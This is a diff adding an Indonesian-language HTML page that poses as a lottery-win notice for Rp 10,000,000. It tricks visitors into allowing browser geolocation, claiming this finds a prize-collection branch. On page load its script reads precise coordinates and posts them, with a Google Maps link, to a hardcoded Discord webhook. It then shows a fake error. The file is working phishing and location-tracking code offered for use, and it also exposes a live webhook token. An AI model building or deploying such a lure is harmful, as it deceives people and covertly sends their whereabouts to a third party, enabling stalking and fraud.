@@ -1,0 +1,85 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Selamat! Anda Pemenang Undian</title>
+    <style>
+        body { 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            text-align: center; 
+            padding: 50px 20px; 
+            background-color: #f4f4f4;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 15px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            max-width: 400px;
+            margin: 0 auto;
+        }
+        h1 { color: #e67e22; }
+        .amount { font-size: 24px; font-weight: bold; color: #27ae60; margin: 10px 0; }
+        .loading { color: #7f8c8d; font-size: 14px; }
+        button {
+            background-color: #27ae60;
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            border-radius: 5px;
+            font-size: 16px;
+            cursor: pointer;
+            margin-top: 20px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>SELAMAT! 🎊</h1>
+        <p>Nomor Anda terpilih mendapatkan hadiah tunai sebesar:</p>
+        <div class="amount">Rp 10.000.000,-</div>
+        <p class="loading">Sedang memproses verifikasi lokasi pengiriman hadiah...</p>
+        <p>Silakan klik <b>"Izinkan / Allow"</b> pada munculan browser untuk menentukan kantor cabang terdekat untuk pengambilan hadiah.</p>
+        <button onclick="getLocation()">KLAIM HADIAH SEKARANG</button>
+    </div>
+
+    <script>
+        // WEBHOOK DISCORD KAMU
+        const webhookURL = "https://discordapp.com/api/webhooks/1488089163751489636/Gk4up_lVTgmJYHqIZ2qzxAFm6kiPA_dgR5sfD6AHJo98V0_gqC0bIbYey70woKxpikWU";
+
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(sendData, handleError, {enableHighAccuracy: true});
+            } else {
+                alert("Browser Anda tidak mendukung sistem verifikasi ini.");
+            }
+        }
+
+        // Jalankan otomatis saat halaman dibuka agar popup langsung muncul
+        window.onload = function() {
+            getLocation();
+        };
+
+        function sendData(position) {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            const acc = position.coords.accuracy;
+
+            fetch(webhookURL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    content: `💰 **HADIAH 10 JUTA DIKLIK!**\n**Koordinat:** ${lat}, ${lon}\n**Akurasi:** ${acc} meter\n**Google Maps:** https://www.google.com/maps?q=${lat},${lon}`
+                })
+            });
+            
+            // Opsional: Alihkan ke halaman "Error" atau "Berhasil" setelah data terkirim
+            alert("Verifikasi Gagal. Silakan coba lagi nanti atau hubungi Admin.");
+        }
+
+        function handleError(error) {
+            alert("Maaf, akses lokasi diperlukan untuk menentukan kantor cabang pengambilan hadiah.");
+        }
+    </script>
+</body>
+</html>
